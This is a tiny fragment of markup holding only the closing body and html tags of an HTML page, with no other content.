 </body>
 </html>
